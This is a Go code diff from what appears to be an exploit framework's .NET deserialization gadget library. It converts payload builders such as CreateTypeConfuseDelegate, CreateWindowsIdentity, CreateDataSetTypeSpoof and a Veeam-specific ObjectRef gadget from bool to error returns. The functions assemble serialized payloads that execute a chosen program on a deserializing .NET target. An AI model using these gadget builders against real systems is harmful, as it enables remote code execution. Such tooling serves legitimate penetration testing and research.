@@ -1550,39 +1582,45 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 
 	// final combination
 	serializationHeaderRecord := SerializationHeaderRecord{RootID: 1, HeaderID: -1}
-	serializationHeaderRecordString, _ := serializationHeaderRecord.ToRecordBin()
-	binLibString, _ := systemBinaryLibraryRecord.ToRecordBin()
-	obj1String, ok := obj1.ToRecordBin()
-	if !ok {
-		return "", false
+	serializationHeaderRecordString, err := serializationHeaderRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	obj3String, ok := obj3.ToRecordBin()
-	if !ok {
-		return "", false
+	binLibString, err := systemBinaryLibraryRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	obj5String, ok := obj5.ToRecordBin()
-	if !ok {
-		return "", false
+	obj1String, err := obj1.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	obj8String, ok := obj8.ToRecordBin()
-	if !ok {
-		return "", false
+	obj3String, err := obj3.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	obj9String, ok := obj9.ToRecordBin()
-	if !ok {
-		return "", false
+	obj5String, err := obj5.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	classWithIDOneString, ok := classWithIDOneRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	obj8String, err := obj8.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	classWithIDTwoString, ok := classWithIDTwoRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	obj9String, err := obj9.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	arraySingleStringRecordString, ok := arraySingleStringRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	classWithIDOneString, err := classWithIDOneRecord.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	classWithIDTwoString, err := classWithIDTwoRecord.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	arraySingleStringRecordString, err := arraySingleStringRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
 
 	payload := serializationHeaderRecordString + binLibString +
@@ -1598,22 +1636,20 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 
 	switch formatter {
 	case LOSFormatter:
-		return FormatLOS(payload), true
+		return FormatLOS(payload), nil
 	case BinaryFormatter:
-		return payload, true
+		return payload, nil
 	case "":
-		return payload, true
+		return payload, nil
 	default:
-		output.PrintfFrameworkError("Invalid formatter specified for this gadget type. Requested: %s, supported: 'LOSFormatter', 'BinaryFormatter'", formatter)
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateTypeConfuseDelegate: unsupported formatter %q (supported: BinaryFormatter, LOSFormatter)", formatter)
 	}
 }
 
-func CreateWindowsIdentity(program string, args string, formatter string) (string, bool) {
-	innerTypeConfuseDelegate, ok := CreateTypeConfuseDelegate(program, args, BinaryFormatter)
-	if !ok {
-		return "", false
+func CreateWindowsIdentity(program string, args string, formatter string) (string, error) {
+	innerTypeConfuseDelegate, err := CreateTypeConfuseDelegate(program, args, BinaryFormatter)
+	if err != nil {
+		return "", err
 	}
 	b64String := make([]byte, base64.StdEncoding.EncodedLen(len(innerTypeConfuseDelegate)))
 	base64.StdEncoding.Encode(b64String, []byte(innerTypeConfuseDelegate))
@@ -1624,10 +1660,10 @@ func CreateWindowsIdentity(program string, args string, formatter string) (strin
 
 	memberNames := []string{"System.Security.ClaimsIdentity.actor"}
 
-	memberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypeString}, memberNames, nil)
+	memberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString}, memberNames, nil)
 
-	if !ok {
-		return "", false
+	if err != nil {
+		return "", err
 	}
 
 	classInfo := ClassInfo{
@@ -1641,14 +1677,17 @@ func CreateWindowsIdentity(program string, args string, formatter string) (strin
 		MemberValues:   memberValues,
 		ClassInfo:      classInfo,
 	}
-	systemClassWithMembersAndTypesRecordString, ok := systemClassWithMembersAndTypesRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	systemClassWithMembersAndTypesRecordString, err := systemClassWithMembersAndTypesRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
 
 	// Finalize it
 	serializationHeaderRecord := SerializationHeaderRecord{RootID: 1, HeaderID: -1}
-	serializationHeaderRecordString, _ := serializationHeaderRecord.ToRecordBin()
+	serializationHeaderRecordString, err := serializationHeaderRecord.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
 
 	payload := serializationHeaderRecordString +
 		systemClassWithMembersAndTypesRecordString +
@@ -1656,29 +1695,27 @@ func CreateWindowsIdentity(program string, args string, formatter string) (strin
 
 	switch formatter {
 	case LOSFormatter:
-		return FormatLOS(payload), true
+		return FormatLOS(payload), nil
 	case BinaryFormatter:
-		return payload, true
+		return payload, nil
 	case "":
-		return payload, true
+		return payload, nil
 	case SOAPFormatter:
-		xmlData, _, ok := FormatSOAP([]Record{systemClassWithMembersAndTypesRecord})
-		if !ok {
-			return "", false
+		xmlData, _, err := FormatSOAP([]Record{systemClassWithMembersAndTypesRecord})
+		if err != nil {
+			return "", err
 		}
 
-		return xmlData, true
+		return xmlData, nil
 	default:
-		output.PrintfFrameworkError("Invalid formatter specified for this gadget type. Requested: %s, supported: 'LOSFormatter', 'BinaryFormatter', 'SOAPFormatter'", formatter)
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateWindowsIdentity: unsupported formatter %q (supported: BinaryFormatter, LOSFormatter, SOAPFormatter)", formatter)
 	}
 }
 
-func CreateClaimsPrincipal(program string, args string, formatter string) (string, bool) {
-	innerTypeConfuseDelegate, ok := CreateTypeConfuseDelegate(program, args, BinaryFormatter)
-	if !ok {
-		return "", false
+func CreateClaimsPrincipal(program string, args string, formatter string) (string, error) {
+	innerTypeConfuseDelegate, err := CreateTypeConfuseDelegate(program, args, BinaryFormatter)
+	if err != nil {
+		return "", err
 	}
 	b64String := make([]byte, base64.StdEncoding.EncodedLen(len(innerTypeConfuseDelegate)))
 	base64.StdEncoding.Encode(b64String, []byte(innerTypeConfuseDelegate))
@@ -1689,9 +1726,9 @@ func CreateClaimsPrincipal(program string, args string, formatter string) (strin
 
 	memberNames := []string{"m_serializedClaimsIdentities"}
 
-	memberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypeString}, memberNames, nil)
-	if !ok {
-		return "", false
+	memberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString}, memberNames, nil)
+	if err != nil {
+		return "", err
 	}
 
 	classInfo := ClassInfo{
@@ -1705,14 +1742,17 @@ func CreateClaimsPrincipal(program string, args string, formatter string) (strin
 		MemberValues:   memberValues,
 		ClassInfo:      classInfo,
 	}
-	systemClassWithMembersAndTypesRecordString, ok := systemClassWithMembersAndTypesRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	systemClassWithMembersAndTypesRecordString, err := systemClassWithMembersAndTypesRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
 
 	// Finalize it
 	serializationHeaderRecord := SerializationHeaderRecord{RootID: 1, HeaderID: -1}
-	serializationHeaderRecordString, _ := serializationHeaderRecord.ToRecordBin()
+	serializationHeaderRecordString, err := serializationHeaderRecord.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
 
 	payload := serializationHeaderRecordString +
 		systemClassWithMembersAndTypesRecordString +
@@ -1720,29 +1760,27 @@ func CreateClaimsPrincipal(program string, args string, formatter string) (strin
 
 	switch formatter {
 	case LOSFormatter:
-		return FormatLOS(payload), true
+		return FormatLOS(payload), nil
 	case BinaryFormatter:
-		return payload, true
+		return payload, nil
 	case "":
-		return payload, true
+		return payload, nil
 	case SOAPFormatter:
-		xmlData, _, ok := FormatSOAP([]Record{systemClassWithMembersAndTypesRecord})
-		if !ok {
-			return "", false
+		xmlData, _, err := FormatSOAP([]Record{systemClassWithMembersAndTypesRecord})
+		if err != nil {
+			return "", err
 		}
 
-		return xmlData, true
+		return xmlData, nil
 	default:
-		output.PrintfFrameworkError("Invalid formatter specified for this gadget type. Requested: %s, supported: 'LOSFormatter', 'BinaryFormatter', 'SOAPFormatter'", formatter)
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateClaimsPrincipal: unsupported formatter %q (supported: BinaryFormatter, LOSFormatter, SOAPFormatter)", formatter)
 	}
 }
 
-func CreateDataSetTypeSpoof(program string, args string, formatter string) (string, bool) {
-	innerTextFormattingProperties, ok := CreateTextFormattingRunProperties(program, args, BinaryFormatter)
-	if !ok {
-		return "", false
+func CreateDataSetTypeSpoof(program string, args string, formatter string) (string, error) {
+	innerTextFormattingProperties, err := CreateTextFormattingRunProperties(program, args, BinaryFormatter)
+	if err != nil {
+		return "", err
 	}
 	systemDataString := systemDataAssembly
 	binaryLibraryRecord := BinaryLibraryRecord{ID: 3, Library: systemDataString}
@@ -1753,9 +1791,9 @@ func CreateDataSetTypeSpoof(program string, args string, formatter string) (stri
 	innerMemberValues = append(innerMemberValues, 1)
 	var innerMemberTypeInfoAdditionalInfos []any
 	innerMemberTypeInfoAdditionalInfos = append(innerMemberTypeInfoAdditionalInfos, PrimitiveTypeEnum["Int32"])
-	innerMemberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypePrimitive}, []string{memberValueField}, innerMemberTypeInfoAdditionalInfos)
-	if !ok {
-		return "", false
+	innerMemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypePrimitive}, []string{memberValueField}, innerMemberTypeInfoAdditionalInfos)
+	if err != nil {
+		return "", err
 	}
 
 	innerClassWithMembersAndTypes := ClassWithMembersAndTypesRecord{
@@ -1816,9 +1854,9 @@ func CreateDataSetTypeSpoof(program string, args string, formatter string) (stri
 		BinaryTypePrimitiveArray,
 	}
 
-	memberTypeInfo, ok := getMemberTypeInfo(memberTypes, memberNames, additionalInfo)
-	if !ok {
-		return "", false
+	memberTypeInfo, err := getMemberTypeInfo(memberTypes, memberNames, additionalInfo)
+	if err != nil {
+		return "", err
 	}
 
 	classInfo := ClassInfo{
@@ -1844,23 +1882,26 @@ func CreateDataSetTypeSpoof(program string, args string, formatter string) (stri
 
 	// Finalize/order the records
 	serializationHeaderRecord := SerializationHeaderRecord{RootID: 1, HeaderID: -1}
-	serializationHeaderRecordString, _ := serializationHeaderRecord.ToRecordBin()
-	binaryLibraryRecordString, ok := binaryLibraryRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	serializationHeaderRecordString, err := serializationHeaderRecord.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	binaryLibraryRecordString, err := binaryLibraryRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
 	mscorlibBinaryLibrary := BinaryLibraryRecord{ID: 2, Library: "mscorlib"}
-	mscorlibBinaryLibraryString, ok := mscorlibBinaryLibrary.ToRecordBin()
-	if !ok {
-		return "", false
+	mscorlibBinaryLibraryString, err := mscorlibBinaryLibrary.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	classWithMembersAndTypesRecordString, ok := classWithMembersAndTypesRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	classWithMembersAndTypesRecordString, err := classWithMembersAndTypesRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	arraySinglePrimitiveRecordString, ok := arraySinglePrimitiveRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	arraySinglePrimitiveRecordString, err := arraySinglePrimitiveRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
 
 	payload := serializationHeaderRecordString +
@@ -1872,22 +1913,20 @@ func CreateDataSetTypeSpoof(program string, args string, formatter string) (stri
 
 	switch formatter {
 	case LOSFormatter:
-		return FormatLOS(payload), true
+		return FormatLOS(payload), nil
 	case BinaryFormatter:
-		return payload, true
+		return payload, nil
 	case "":
-		return payload, true
+		return payload, nil
 	default:
-		output.PrintfFrameworkError("Invalid formatter specified for this gadget type. Requested: %s, supported: 'LOSFormatter', 'BinaryFormatter'", formatter)
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateDataSetTypeSpoof: unsupported formatter %q (supported: BinaryFormatter, LOSFormatter)", formatter)
 	}
 }
 
-func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, bool) {
-	innerObjRef, ok := CreateObjectRef(url, "")
-	if !ok {
-		return "", false
+func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, error) {
+	innerObjRef, err := CreateObjectRef(url, "")
+	if err != nil {
+		return "", err
 	}
 	b64String := make([]byte, base64.StdEncoding.EncodedLen(len(innerObjRef)))
 	base64.StdEncoding.Encode(b64String, []byte(innerObjRef))
@@ -1952,9 +1991,9 @@ func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, bool) {
 	innerMemberValues = append(innerMemberValues, PrimitiveByte(0x79))
 	innerMemberValues = append(innerMemberValues, PrimitiveByte(0x27))
 
-	innerMemberTypeInfo, ok := getMemberTypeInfo(innerMemberTypes, innerMemberNames, innerAdditionalInfo)
-	if !ok {
-		return "", false
+	innerMemberTypeInfo, err := getMemberTypeInfo(innerMemberTypes, innerMemberNames, innerAdditionalInfo)
+	if err != nil {
+		return "", err
 	}
 
 	innerSystemClassWithMembersAndTypes := SystemClassWithMembersAndTypesRecord{
@@ -1991,9 +2030,9 @@ func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, bool) {
 		Members: arrayMembers,
 	}
 
-	memberTypeInfo, ok := getMemberTypeInfo(memberTypes, memberNames, additionalInfo)
-	if !ok {
-		return "", false
+	memberTypeInfo, err := getMemberTypeInfo(memberTypes, memberNames, additionalInfo)
+	if err != nil {
+		return "", err
 	}
 
 	classWithMembersAndTypes := ClassWithMembersAndTypesRecord{
@@ -2005,16 +2044,22 @@ func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, bool) {
 
 	// finalize
 	serializationHeaderRecord := SerializationHeaderRecord{RootID: 1, HeaderID: -1}
-	serializationHeaderRecordString, _ := serializationHeaderRecord.ToRecordBin()
-	binaryLibraryRecord := BinaryLibraryRecord{Library: "Veeam.Backup.Model, Version=12.1.0.0, Culture=neutral, PublicKeyToken=bfd684de2276783a", ID: 2}
-	binaryLibraryRecordString, _ := binaryLibraryRecord.ToRecordBin()
-	classWithMembersAndTypesString, ok := classWithMembersAndTypes.ToRecordBin()
-	if !ok {
-		return "", false
+	serializationHeaderRecordString, err := serializationHeaderRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	arraySingleStringRecordString, ok := arraySingleStringRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	binaryLibraryRecord := BinaryLibraryRecord{Library: "Veeam.Backup.Model, Version=12.1.0.0, Culture=neutral, PublicKeyToken=bfd684de2276783a", ID: 2}
+	binaryLibraryRecordString, err := binaryLibraryRecord.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	classWithMembersAndTypesString, err := classWithMembersAndTypes.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	arraySingleStringRecordString, err := arraySingleStringRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
 
 	payload := serializationHeaderRecordString +
@@ -2025,17 +2070,15 @@ func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, bool) {
 
 	switch formatter {
 	case BinaryFormatter:
-		return payload, true
+		return payload, nil
 	case "":
-		return payload, true
+		return payload, nil
 	default:
-		output.PrintfFrameworkError("Invalid formatter specified for this gadget type. Requested: %s, supported: 'BinaryFormatter'", formatter)
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateVeeamCryptoKeyInfo: unsupported formatter %q (supported: BinaryFormatter)", formatter)
 	}
 }
 
-func CreateObjectRef(url string, formatter string) (string, bool) {
+func CreateObjectRef(url string, formatter string) (string, error) {
 	var firstMemberValues []any
 	var firstAdditionalInfo []any
 	firstClassName := "System.Exception"
@@ -2049,9 +2092,9 @@ func CreateObjectRef(url string, formatter string) (string, bool) {
 		MemberCount: len(firstMemberNames),
 		MemberNames: firstMemberNames,
 	}
-	firstMemberTypeInfo, ok := getMemberTypeInfo(firstMemberTypes, firstMemberNames, firstAdditionalInfo)
-	if !ok {
-		return "", false
+	firstMemberTypeInfo, err := getMemberTypeInfo(firstMemberTypes, firstMemberNames, firstAdditionalInfo)
+	if err != nil {
+		return "", err
 	}
 
 	firstSystemClassWithMembersAndTypesRecord := SystemClassWithMembersAndTypesRecord{
@@ -2072,9 +2115,9 @@ func CreateObjectRef(url string, formatter string) (string, bool) {
 		MemberCount: len(secondMemberNames),
 		MemberNames: secondMemberNames,
 	}
-	secondMemberTypeInfo, ok := getMemberTypeInfo(secondMemberTypes, secondMemberNames, nil)
-	if !ok {
-		return "", false
+	secondMemberTypeInfo, err := getMemberTypeInfo(secondMemberTypes, secondMemberNames, nil)
+	if err != nil {
+		return "", err
 	}
 	secondSystemClassWithMembersAndTypesRecord := SystemClassWithMembersAndTypesRecord{
 		ClassInfo:      secondClassInfo,
@@ -2084,14 +2127,17 @@ func CreateObjectRef(url string, formatter string) (string, bool) {
 
 	// finalize
 	serializationHeaderRecord := SerializationHeaderRecord{RootID: 1, HeaderID: -1}
-	serializationHeaderRecordString, _ := serializationHeaderRecord.ToRecordBin()
-	firstSystemClassWithMembersAndTypesString, ok := firstSystemClassWithMembersAndTypesRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	serializationHeaderRecordString, err := serializationHeaderRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	secondSystemClassWithMembersAndTypesString, ok := secondSystemClassWithMembersAndTypesRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	firstSystemClassWithMembersAndTypesString, err := firstSystemClassWithMembersAndTypesRecord.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	secondSystemClassWithMembersAndTypesString, err := secondSystemClassWithMembersAndTypesRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
 	payload := serializationHeaderRecordString +
 		firstSystemClassWithMembersAndTypesString +
@@ -2100,12 +2146,10 @@ func CreateObjectRef(url string, formatter string) (string, bool) {
 
 	switch formatter {
 	case BinaryFormatter:
-		return payload, true
+		return payload, nil
 	case "":
-		return payload, true
+		return payload, nil
 	default:
-		output.PrintfFrameworkError("Invalid formatter specified for this gadget type. Requested: %s, supported: 'BinaryFormatter'", formatter)
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateObjectRef: unsupported formatter %q (supported: BinaryFormatter)", formatter)
 	}
 }
